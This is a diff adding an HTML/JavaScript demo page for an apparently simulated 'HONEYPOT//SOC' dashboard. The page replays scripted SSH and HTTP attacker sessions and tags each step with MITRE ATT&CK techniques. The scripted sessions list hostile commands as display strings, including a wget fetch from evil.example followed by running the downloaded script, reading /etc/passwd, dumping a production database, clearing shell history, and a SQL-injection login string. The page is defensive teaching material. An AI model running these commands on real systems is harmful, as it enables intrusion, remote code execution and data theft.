@@ -1,0 +1,76 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>HONEYPOT//SOC — AI Honeypot Server</title>
+<style>
+*{box-sizing:border-box}body{margin:0;background:#020604;color:#33ff99;font-family:ui-monospace,Menlo,Consolas,monospace;overflow-x:hidden}
+body:before{content:"";position:fixed;inset:0;background:repeating-linear-gradient(0deg,rgba(51,255,153,.04) 0 1px,transparent 1px 3px);pointer-events:none;z-index:9}
+header{display:flex;justify-content:space-between;align-items:center;padding:18px 28px;border-bottom:1px solid #123d28;background:linear-gradient(90deg,#02120a,#061f12)}
+h1{margin:0;font-size:clamp(22px,4vw,42px);letter-spacing:.12em;text-shadow:0 0 18px #33ff99}
+h1 span{color:#ff3355;text-shadow:0 0 18px #ff3355}.sub{color:#7ddbb0;font-size:12px;letter-spacing:.25em}
+.live{border:1px solid #ff3355;color:#ff3355;padding:8px 14px;border-radius:999px;animation:pulse 1.4s infinite}
+@keyframes pulse{50%{opacity:.35}}
+main{display:grid;grid-template-columns:1.6fr 1fr;gap:18px;padding:22px;max-width:1400px;margin:auto}
+@media(max-width:900px){main{grid-template-columns:1fr}}
+.panel{border:1px solid #16452e;background:rgba(3,18,11,.92);border-radius:14px;padding:18px;box-shadow:0 0 40px rgba(51,255,153,.08)}
+.panel h2{margin:0 0 14px;font-size:13px;letter-spacing:.3em;color:#8affc4}
+#term{height:520px;overflow:auto;font-size:14px;line-height:1.65;white-space:pre-wrap}
+.prompt{color:#00d4ff}.atk{color:#fff}.out{color:#7ddbb0}.alert{color:#ff3355;font-weight:700}.warn{color:#ffcc00}
+button{background:#062b18;color:#33ff99;border:1px solid #33ff99;padding:12px 18px;border-radius:10px;font:inherit;cursor:pointer;margin:6px 6px 0 0}
+button:hover{background:#33ff99;color:#02120a;box-shadow:0 0 22px #33ff99}
+.gauge{height:22px;background:#0a2416;border-radius:999px;overflow:hidden}.gauge i{display:block;height:100%;width:0;background:linear-gradient(90deg,#33ff99,#ffcc00,#ff3355);transition:width .6s}
+.big{font-size:54px;font-weight:800}.grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.stat{border:1px solid #16452e;border-radius:12px;padding:14px}.stat b{font-size:30px;display:block;color:#fff}
+.chip{display:inline-block;border:1px solid #ffcc00;color:#ffcc00;border-radius:999px;padding:5px 10px;margin:4px;font-size:12px}
+.chip.hot{border-color:#ff3355;color:#ff3355;box-shadow:0 0 14px rgba(255,51,85,.5)}
+footer{padding:20px 28px;color:#5f9c7d;font-size:12px}
+</style></head><body>
+<header><div><h1>HONEYPOT<span>//SOC</span></h1><div class="sub">FAKE SERVER · REAL INTELLIGENCE · SYNTHETIC ONLY</div></div><div class="live">● TRAP ARMED</div></header>
+<main>
+<section class="panel"><h2>ATTACKER SESSION — LIVE REPLAY</h2><div id="term"></div>
+<button onclick="replay()">▶ Replay SSH Attack</button><button onclick="httpProbe()">🌐 HTTP Probe</button><button onclick="resetAll()">↺ Reset</button></section>
+<aside>
+<div class="panel"><h2>THREAT RISK</h2><div class="big" id="risk">0</div><div class="gauge"><i id="bar"></i></div><p id="verdict">LOW — waiting for attacker…</p></div>
+<div class="panel" style="margin-top:18px"><h2>SESSION INTEL</h2><div class="grid">
+<div class="stat"><b id="events">0</b>events recorded</div><div class="stat"><b id="techs">0</b>MITRE techniques</div>
+<div class="stat"><b>2</b>channels SSH+HTTP</div><div class="stat"><b>0</b>real secrets exposed</div></div></div>
+<div class="panel" style="margin-top:18px"><h2>MITRE ATT&CK MAP</h2><div id="mitre"></div>
+<p style="color:#7ddbb0;font-size:13px">Every command is classified, scored and fingerprinted. The attacker thinks they broke in. We learn exactly how.</p></div>
+</aside></main>
+<footer>Defensive research demo · All IPs, credentials and files are decoys · Built by SHREYAS A SHETTY</footer>
+<script>
+const term=document.getElementById('term');let risk=0,events=0,techs=new Set(),busy=false;
+const ssh=[
+["login deploy:deploy123","Welcome to Ubuntu 22.04 LTS (decoy)","T1110 Credential Access",8],
+["whoami","deploy","T1033 Discovery",4],["id","uid=1000(deploy) groups=sudo","T1033 Discovery",4],
+["ls","app.py  requirements.txt  .env.example","T1083 Discovery",6],
+["cat /etc/passwd","root:x:0:0:root:/root:/bin/bash …","T1033 Discovery",4],
+["nmap 192.168.1.0/24","22/tcp open  80/tcp open  3306/tcp open","T1046 Discovery",10],
+["wget http://evil.example/x.sh","200 OK — payload quarantined","T1105 C2",16],
+["chmod +x x.sh && bash x.sh","simulated execution","T1059 Execution",14],
+["sudo -i","Sorry, try again.","T1548 PrivEsc",16],
+["crontab -e","persistence attempt recorded","T1053 Persistence",18],
+["mysqldump prod > /tmp/d.sql","decoy dump created","T1048 Exfiltration",18],
+["history -c","nice try — already recorded","T1070 Defense Evasion",18]];
+const http=[["GET /admin","200 Admin Login (decoy)","T1190 Initial Access",10],
+["GET /.env","APP_KEY=decoy-not-real","T1083 Discovery",12],
+["POST /login  ' OR 1=1 --","SQLi classified","T1190 Initial Access",16]];
+function line(html){term.innerHTML+=html+"\n";term.scrollTop=term.scrollHeight}
+function update(){risk=Math.min(100,risk);document.getElementById('risk').textContent=risk;
+document.getElementById('bar').style.width=risk+'%';document.getElementById('events').textContent=events;
+document.getElementById('techs').textContent=techs.size;
+document.getElementById('verdict').textContent=(risk>=70?'🔴 CRITICAL':risk>=40?'🟠 HIGH':risk>=15?'🟡 MEDIUM':'🟢 LOW')+' — session fingerprinted';}
+async function run(rows,label){if(busy)return;busy=true;line(`<span class="warn">── ${label} ──</span>`);
+for(const[c,o,t,s]of rows){await new Promise(r=>setTimeout(r,650));
+line(`<span class="prompt">attacker@prod-api-03:~$</span> <span class="atk">${c}</span>`);
+line(`<span class="out">${o}</span>  <span class="alert">[${t}]</span>`);
+risk+=s;events++;techs.add(t.split(' ')[0]);
+document.getElementById('mitre').innerHTML=[...techs].map(x=>`<span class="chip ${risk>60?'hot':''}">${x}</span>`).join('');update();}
+line('<span class="alert">⚠ SESSION RECORDED · IOCs EXTRACTED · ATTACKER CONTAINED IN DECOY</span>');busy=false}
+function replay(){run(ssh,'SSH HONEYPOT · 203.0.113.44')}
+function httpProbe(){run(http,'HTTP HONEYPOT · 198.51.100.9')}
+function resetAll(){term.innerHTML='';risk=0;events=0;techs.clear();document.getElementById('mitre').innerHTML='';update();boot()}
+function boot(){line('<span class="out">SSH-2.0-OpenSSH_8.9p1 Ubuntu · port 22 decoy listening…</span>');
+line('<span class="out">HTTP admin decoy listening on /admin /.env /wp-admin…</span>');
+line('<span class="warn">Waiting for attacker. Press Replay.</span>')}
+boot();update();
+</script></body></html>
